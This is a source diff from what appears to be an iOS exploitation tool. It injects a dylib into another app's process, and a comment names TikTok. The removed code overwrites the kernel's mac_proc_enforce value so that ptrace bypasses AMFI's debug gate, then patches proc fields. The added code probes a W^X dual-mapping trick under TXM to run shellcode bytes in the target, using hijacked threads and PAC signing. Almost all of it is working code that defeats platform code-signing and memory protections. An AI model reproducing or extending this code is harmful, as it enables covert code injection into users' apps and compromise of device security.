@@ -9277,12 +9277,13 @@ static BOOL RCDuoTranslateSharedCacheAddress(
     return YES;
 }
 
-static BOOL RCDuoRemoteDispatch(
+static BOOL RCDuoRemoteDispatchArgs(
     RCDuoPACSigner *signer, uint64_t targetThread,
     uint64_t targetOriginalOptions, mach_port_t exceptionPort,
     RCDuoExceptionMessage *pending, BOOL *pendingActive,
     uint64_t function, const uint64_t *arguments, NSUInteger argumentCount,
     const uint64_t *calleeSavedData, NSUInteger calleeSavedCount,
+    BOOL rawTarget, uint64_t overrideSP,
     uint64_t *result, krw_log_block_t logger, NSError **error,
     NSString *label) {
     if (!*pendingActive || !function || argumentCount > 8 ||
@@ -9293,7 +9294,15 @@ static BOOL RCDuoRemoteDispatch(
     }
 
     uint64_t targetFunction = 0;
-    if (!RCDuoTranslateSharedCacheAddress(
+    if (rawTarget) {
+        targetFunction = function & kDuoUserVAMask;
+        if (!targetFunction) {
+            if (error) *error = RCError(160,
+                [NSString stringWithFormat:
+                    @"invalid raw remote dispatch %@", label]);
+            return NO;
+        }
+    } else if (!RCDuoTranslateSharedCacheAddress(
             signer, function, YES, &targetFunction, error, label)) {
         return NO;
     }
@@ -9323,6 +9332,7 @@ static BOOL RCDuoRemoteDispatch(
                      RCArmThreadState64KernelSignedLR);
     state.pc = signedPC;
     state.lr = signedLR;
+    if (overrideSP) state.sp = overrideSP;
     memset(state.x, 0, 8 * sizeof(state.x[0]));
     for (NSUInteger index = 0; index < argumentCount; ++index)
         state.x[index] = arguments[index];
@@ -9355,6 +9365,20 @@ static BOOL RCDuoRemoteDispatch(
     }
     if (result) *result = next.state.x[0];
     return YES;
+}
+
+static BOOL RCDuoRemoteDispatch(
+    RCDuoPACSigner *signer, uint64_t targetThread,
+    uint64_t targetOriginalOptions, mach_port_t exceptionPort,
+    RCDuoExceptionMessage *pending, BOOL *pendingActive,
+    uint64_t function, const uint64_t *arguments, NSUInteger argumentCount,
+    const uint64_t *calleeSavedData, NSUInteger calleeSavedCount,
+    uint64_t *result, krw_log_block_t logger, NSError **error,
+    NSString *label) {
+    return RCDuoRemoteDispatchArgs(signer, targetThread,
+        targetOriginalOptions, exceptionPort, pending, pendingActive,
+        function, arguments, argumentCount, calleeSavedData,
+        calleeSavedCount, NO, 0, result, logger, error, label);
 }
 
 static uint64_t RCDuoClass(RCDuoPACSigner *signer, const char *name) {
@@ -11857,208 +11881,124 @@ static BOOL RCDuoInjectDylibBodyLocal(
             (const uint8_t *)(uintptr_t)pathBuf, strlen(pathBuf) + 1,
             setjmpFn, logger, &operationError)) goto cleanup;
 
-    /* Temporary MAC process-enforcement bypass + PT_TRACE_ME:
-     * cs_allow_invalid(TikTok) sets CS_DEBUGGED in its proc_ro flags and asks
-     * TXM to allow invalid code / debug regions for the address space.  We
-     * clear mac_proc_enforce only for the duration of the ptrace syscall so
-     * mac_proc_check_debug() skips AMFI's debug gate.  The parent process
-     * receives the same cs_allow_invalid call from the kernel. */
+    /* Probe whether TXM allows executing an anonymous page through a second
+     * executable mapping (the classic W^X dual-map JIT layout).  If this
+     * works we can execute a small in-target loader/hook without touching
+     * AMFI's read-only policy data. */
     {
-        uint64_t slide = krw_info().kernelSlide;
-        /* qword at 0xb2f01b0: low dword = another mac_*_enforce, high dword =
-         * mac_proc_enforce (derived from the proc_enforce sysctl_oid). */
-        macEnforceSlot = UINT64_C(0xfffffff00b2f01b0) + slide;
-        BOOL enforceRead = RCRead64(macEnforceSlot, &macEnforceOriginal,
-                                    &macEnforceError,
-                                    @"mac_proc_enforce read");
-        RCLog(logger,
-              @"RC DUO INJECT debug_gate step=enforce_read ok=%d slot=0x%016llx value=0x%016llx",
-              enforceRead, (unsigned long long)macEnforceSlot,
-              (unsigned long long)macEnforceOriginal);
-        if (!enforceRead || (uint32_t)(macEnforceOriginal >> 32) == 0) {
-            operationError = macEnforceError ?: RCError(280,
-                @"unexpected mac_proc_enforce slot contents");
-            goto cleanup;
+        uint64_t mmeFn = 0, mvmFn = 0, taskSelfSym = 0, memcpyFn = 0;
+        (void)RCDuoResolveRemoteSymbol("mach_make_memory_entry_64", &mmeFn, NULL);
+        (void)RCDuoResolveRemoteSymbol("mach_vm_map", &mvmFn, NULL);
+        (void)RCDuoResolveRemoteSymbol("mach_task_self_", &taskSelfSym, NULL);
+        (void)RCDuoResolveRemoteSymbol("memcpy", &memcpyFn, NULL);
+        uint64_t taskPort = 0;
+        if (mmeFn && mvmFn && taskSelfSym) {
+            uint8_t pb[4] = {0};
+            if (RCDuoReadTargetMemoryViaAperture(targetProc,
+                    taskSelfSym, pb, 4, logger, NULL))
+                memcpy(&taskPort, pb, 4);
         }
-        uint64_t ppid = 0;
-        BOOL ppidCallOK = getppidFn && RCDuoCallRemote(signer, targetThread,
-            targetOriginalOptions, exceptionPort, pending, pendingActive,
-            getppidFn, 0, 0, 0, 0, &ppid, logger, &operationError,
-            @"debug-getppid");
-        RCLog(logger, @"RC DUO INJECT debug_gate target_ppid_ok=%d ppid=%llu",
-              ppidCallOK, (unsigned long long)ppid);
-        /* Snapshot writable struct proc so we can undo P_LTRACED/p_oppid. */
-        BOOL snapBefore = NO;
-        if (RCReadSessionBegin(&operationError, @"proc snapshot before")) {
-            snapBefore = RCRead(targetProc, procBefore, sizeof(procBefore),
-                                &operationError, @"proc snapshot before");
-            NSError *snapEndErr = nil;
-            BOOL ended = RCReadSessionEnd(&snapEndErr,
-                                          @"proc snapshot before");
-            if (!ended) {
-                snapBefore = NO;
-                if (!operationError) operationError = snapEndErr;
-            }
-        }
-        RCLog(logger, @"RC DUO INJECT debug_gate snap_before=%d", snapBefore);
-        uint64_t zeroedEnforce = macEnforceOriginal & 0xffffffffULL;
-        macEnforceCleared = YES;
-        if (!RCWrite64(macEnforceSlot, zeroedEnforce, &operationError,
-                       @"mac_proc_enforce clear")) {
-            macEnforceCleared = NO;
-            goto cleanup;
-        }
-        uint64_t ptraceRet = ~0ULL;
-        BOOL ptraceCallOK = NO;
-        if (ptraceFn) {
-            ptraceCallOK = RCDuoCallRemote(signer, targetThread,
-                targetOriginalOptions, exceptionPort, pending, pendingActive,
-                ptraceFn, 0 /* PT_TRACE_ME */, 0, 0, 0, &ptraceRet, logger,
-                &operationError, @"debug-ptrace-trace-me");
-        } else {
-            uint64_t scArgs[5] = { 26 /* SYS_ptrace */, 0, 0, 0, 0 };
-            ptraceCallOK = RCDuoRemoteDispatch(signer, targetThread,
-                targetOriginalOptions, exceptionPort, pending, pendingActive,
-                syscallFn, scArgs, 5, NULL, 0, &ptraceRet, logger,
-                &operationError, @"debug-ptrace-trace-me-syscall");
-        }
-        /* Restore mac_proc_enforce immediately. */
-        NSError *restoreEnforceError = nil;
-        BOOL enforceRestored = RCWrite64(macEnforceSlot, macEnforceOriginal,
-            &restoreEnforceError, @"mac_proc_enforce restore");
-        if (enforceRestored) {
-            macEnforceCleared = NO;
-        } else {
-            RCLog(logger,
-                  @"RC DUO INJECT debug_gate enforce_restore=FAIL error=%@",
-                  restoreEnforceError.localizedDescription ?: @"unknown");
-            if (!operationError) operationError = restoreEnforceError;
-        }
-        uint32_t ptraceErrno = 0;
-        if (errnoFn) {
-            uint64_t errnoPtr = 0;
-            if (RCDuoCallRemote(signer, targetThread,
+        uint64_t rwPage = 0, stkPage = 0;
+        if (taskPort && mmapFn) {
+            uint64_t mmapArgs[6] = { 0, 0x4000, 3 /* R|W */,
+                0x1002 /* PRIVATE|ANON */, (uint64_t)-1, 0 };
+            if (!RCDuoRemoteDispatch(signer, targetThread,
                     targetOriginalOptions, exceptionPort, pending,
-                    pendingActive, errnoFn, 0, 0, 0, 0, &errnoPtr, logger,
-                    &operationError, @"debug-errno-ptr") && errnoPtr) {
-                uint8_t eb[4] = {0};
-                if (RCDuoReadTargetMemoryViaAperture(targetProc,
-                        errnoPtr & kDuoUserVAMask, eb, 4, logger, NULL))
-                    memcpy(&ptraceErrno, eb, 4);
+                    pendingActive, mmapFn, mmapArgs, 6, NULL, 0, &rwPage,
+                    logger, &operationError, @"probe-mmap-rw")) {
+                rwPage = 0;
+            }
+            rwPage &= kDuoUserVAMask;
+            if (rwPage) {
+                RCDuoRemoteDispatch(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, mmapFn, mmapArgs, 6, NULL, 0, &stkPage,
+                    logger, &operationError, @"probe-mmap-stk");
+                stkPage &= kDuoUserVAMask;
             }
         }
         RCLog(logger,
-              @"RC DUO INJECT debug_gate ptrace_ok=%d ret=0x%016llx errno=%u enforce_restored=%d",
-              ptraceCallOK, (unsigned long long)ptraceRet, ptraceErrno,
-              enforceRestored);
-        if (ptraceCallOK && ptraceRet == 0) {
-            /* Read flags immediately after cs_allow_invalid. */
-            uint64_t statusBuf = scratch + 0x100;
-            uint64_t statusRet = 0;
-            uint8_t sb[8] = {0};
-            BOOL sOK = RCDuoCallRemote(signer, targetThread,
+              @"RC DUO INJECT shellcode_probe step=prep rw=0x%016llx stk=0x%016llx task=0x%x mme=0x%016llx mvm=0x%016llx",
+              (unsigned long long)rwPage, (unsigned long long)stkPage,
+              taskPort, (unsigned long long)mmeFn, (unsigned long long)mvmFn);
+        if (taskPort && rwPage && stkPage) {
+            /* Write a 4-byte "ret" (0xd65f03c0) at the start of rwPage. */
+            uint8_t retCode[8] = { 0xc0, 0x03, 0x5f, 0xd6, 0, 0, 0, 0 };
+            uint64_t sizeVal = 0x4000, zeroVal = 0;
+            BOOL spillOK = RCDuoRemoteSpill(signer, targetThread,
                     targetOriginalOptions, exceptionPort, pending,
-                    pendingActive, csopsFn, (uint64_t)(uint32_t)targetPID,
-                    0, statusBuf, 4, &statusRet, logger, &operationError,
-                    @"debug-csops-status-after") &&
-                RCDuoReadTargetMemoryViaAperture(targetProc, statusBuf,
-                    sb, 4, logger, NULL);
-            uint32_t newFlags = sOK ? RCDuoLE32(sb) : 0;
+                    pendingActive, rwPage, retCode, 4, setjmpFn, logger,
+                    &operationError) &&
+                RCDuoRemoteSpill(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, scratch + 0x200,
+                    (const uint8_t *)&sizeVal, 8, setjmpFn, logger,
+                    &operationError) &&
+                RCDuoRemoteSpill(signer, targetThread,
+                    targetOriginalOptions, exceptionPort, pending,
+                    pendingActive, scratch + 0x220,
+                    (const uint8_t *)&zeroVal, 8, setjmpFn, logger,
+                    &operationError);
+            RCLog(logger, @"RC DUO INJECT shellcode_probe spill_ok=%d", spillOK);
+            uint64_t mmeRet = ~0ULL;
+            uint64_t mmeArgs[6] = { taskPort, scratch + 0x200, 0,
+                7 /* R|W|X */, scratch + 0x210, 0 };
+            BOOL mmeOK = spillOK && RCDuoRemoteDispatch(signer, targetThread,
+                targetOriginalOptions, exceptionPort, pending, pendingActive,
+                mmeFn, mmeArgs, 6, NULL, 0, &mmeRet, logger,
+                &operationError, @"probe-mme64");
+            uint32_t objPort = 0;
+            uint8_t portBuf[4] = {0};
+            if (mmeOK && RCDuoReadTargetMemoryViaAperture(targetProc,
+                    scratch + 0x210, portBuf, 4, logger, NULL))
+                memcpy(&objPort, portBuf, 4);
             RCLog(logger,
-                  @"RC DUO INJECT debug_gate csflags_after ok=%d flags=0x%08x debugged=%d",
-                  sOK, newFlags, (newFlags & 0x10000000U) ? 1 : 0);
-            /* Diff struct proc snapshot, log changes, and undo P_LTRACED and
-             * p_oppid so the target never stops waiting for an absent tracer. */
-            BOOL snapAfter = NO;
-            if (RCReadSessionBegin(&operationError,
-                                   @"proc snapshot after")) {
-                snapAfter = RCRead(targetProc, procAfter,
-                                   sizeof(procAfter), &operationError,
-                                   @"proc snapshot after");
-                NSError *snapEndErr = nil;
-                BOOL ended = RCReadSessionEnd(&snapEndErr,
-                                              @"proc snapshot after");
-                if (!ended) {
-                    snapAfter = NO;
-                    if (!operationError) operationError = snapEndErr;
-                }
-            }
-            uint32_t lflagOff = 0, oppidOff = 0;
-            if (snapAfter) {
-                for (uint32_t off = 0; off + 4 <= sizeof(procAfter); off += 4) {
-                    uint32_t b = 0, a = 0;
-                    memcpy(&b, procBefore + off, 4);
-                    memcpy(&a, procAfter + off, 4);
-                    if (b == a) continue;
-                    RCLog(logger,
-                          @"RC DUO INJECT debug_gate proc_diff off=0x%x before=0x%08x after=0x%08x",
-                          off, b, a);
-                    if (!lflagOff && !(b & 0x400U) && (a & 0x400U) &&
-                        ((b | 0x400U) == a))
-                        lflagOff = off;
-                    if (!oppidOff && ppid && b == 0 &&
-                        a == (uint32_t)ppid)
-                        oppidOff = off;
-                }
-            }
-            if (lflagOff) {
-                uint64_t aligned = targetProc + (lflagOff & ~7U);
-                uint64_t q = 0;
-                if (RCRead64(aligned, &q, &operationError,
-                             @"proc lflag read")) {
-                    uint32_t b = 0;
-                    memcpy(&b, procBefore + lflagOff, 4);
-                    if (lflagOff & 4U)
-                        q = (q & 0xffffffffULL) | ((uint64_t)b << 32);
-                    else
-                        q = (q & ~0xffffffffULL) | b;
-                    if (RCWrite64(aligned, q, &operationError,
-                                  @"proc lflag restore"))
-                        RCLog(logger,
-                              @"RC DUO INJECT debug_gate lflag_restored off=0x%x before=0x%08x",
-                              lflagOff, b);
-                }
-            } else {
-                RCLog(logger, @"RC DUO INJECT debug_gate lflag_not_found");
-            }
-            if (oppidOff) {
-                uint64_t aligned = targetProc + (oppidOff & ~7U);
-                uint64_t q = 0;
-                if (RCRead64(aligned, &q, &operationError,
-                             @"proc oppid read")) {
-                    uint32_t b = 0;
-                    memcpy(&b, procBefore + oppidOff, 4);
-                    if (oppidOff & 4U)
-                        q = (q & 0xffffffffULL) | ((uint64_t)b << 32);
-                    else
-                        q = (q & ~0xffffffffULL) | b;
-                    if (RCWrite64(aligned, q, &operationError,
-                                  @"proc oppid restore"))
-                        RCLog(logger,
-                              @"RC DUO INJECT debug_gate oppid_restored off=0x%x value=0x%08x",
-                              oppidOff, b);
-                }
-            }
-            /* Probe whether anonymous RX mappings now work under TXM. */
-            if (mmapFn && mprotectFn) {
-                uint64_t p = 0, mret = ~0ULL, rret = ~0ULL;
-                BOOL pOK = RCDuoCallRemote(signer, targetThread,
+                  @"RC DUO INJECT shellcode_probe step=mme64 ok=%d ret=0x%llx obj_port=0x%x",
+                  mmeOK, (unsigned long long)mmeRet, objPort);
+            if (mmeOK && objPort) {
+                uint64_t stackArgs[3] = { 5 /* R|X */, 5 /* R|X */, 0 };
+                uint64_t stackPtr = stkPage + 0x3800;
+                BOOL stkSpillOK = RCDuoRemoteSpill(signer, targetThread,
                     targetOriginalOptions, exceptionPort, pending,
-                    pendingActive, mmapFn, 0, 0x4000, 3 /* R|W */,
-                    0x1002 /* PRIVATE|ANON */, &p, logger, &operationError,
-                    @"debug-anon-mmap") &&
-                    RCDuoCallRemote(signer, targetThread,
-                    targetOriginalOptions, exceptionPort, pending,
-                    pendingActive, mprotectFn, p & kDuoUserVAMask, 0x4000,
-                    5 /* R|X */, 0, &mret, logger, &operationError,
-                    @"debug-anon-mprotect-rx");
-                (void)rret;
+                    pendingActive, stackPtr, (const uint8_t *)stackArgs,
+                    24, setjmpFn, logger, &operationError);
+                uint64_t mvmArgs[8] = { taskPort, scratch + 0x220, 0x4000,
+                    0, 1 /* VM_FLAGS_ANYWHERE */, (uint64_t)objPort, 0,
+                    0 /* copy */ };
+                uint64_t savedSP = pending->state.sp;
+                uint64_t mvmRet = ~0ULL;
+                BOOL mvmOK = stkSpillOK && RCDuoRemoteDispatchArgs(
+                    signer, targetThread, targetOriginalOptions,
+                    exceptionPort, pending, pendingActive, mvmFn,
+                    mvmArgs, 8, NULL, 0, NO, stackPtr, &mvmRet, logger,
+                    &operationError, @"probe-mach-vm-map-rx");
+                pending->state.sp = savedSP;
+                uint64_t rxPage = 0;
+                uint8_t rxb[8] = {0};
+                if (mvmOK && RCDuoReadTargetMemoryViaAperture(targetProc,
+                        scratch + 0x220, rxb, 8, logger, NULL))
+                    memcpy(&rxPage, rxb, 8);
                 RCLog(logger,
-                      @"RC DUO INJECT debug_gate anon_rx_ok=%d page=0x%016llx mprotect_ret=0x%016llx",
-                      pOK, (unsigned long long)(p & kDuoUserVAMask),
-                      (unsigned long long)mret);
+                      @"RC DUO INJECT shellcode_probe step=mach_vm_map ok=%d ret=0x%llx rx=0x%016llx mode_nt=%d",
+                      mvmOK, (unsigned long long)mvmRet,
+                      (unsigned long long)rxPage,
+                      (pending->state.flags & RCArmThreadState64NoPtrauth) ? 1 : 0);
+                if (mvmOK && rxPage) {
+                    uint64_t callArgs[4] = { 0x1234, 0, 0, 0 };
+                    uint64_t shellRet = 0;
+                    BOOL shellOK = RCDuoRemoteDispatchArgs(signer,
+                        targetThread, targetOriginalOptions, exceptionPort,
+                        pending, pendingActive, rxPage, callArgs, 4, NULL, 0,
+                        YES, 0, &shellRet, logger, &operationError,
+                        @"probe-exec-anon-rx");
+                    RCLog(logger,
+                          @"RC DUO INJECT shellcode_probe exec_ok=%d ret=0x%llx expected=0x1234",
+                          shellOK, (unsigned long long)shellRet);
+                }
             }
         }
+        /* Clear any probe error before the real dlopen attempt. */
+        operationError = nil;
     }
     BOOL dlopenCallOK = RCDuoCallRemote(signer, targetThread,
             targetOriginalOptions, exceptionPort, pending, pendingActive,
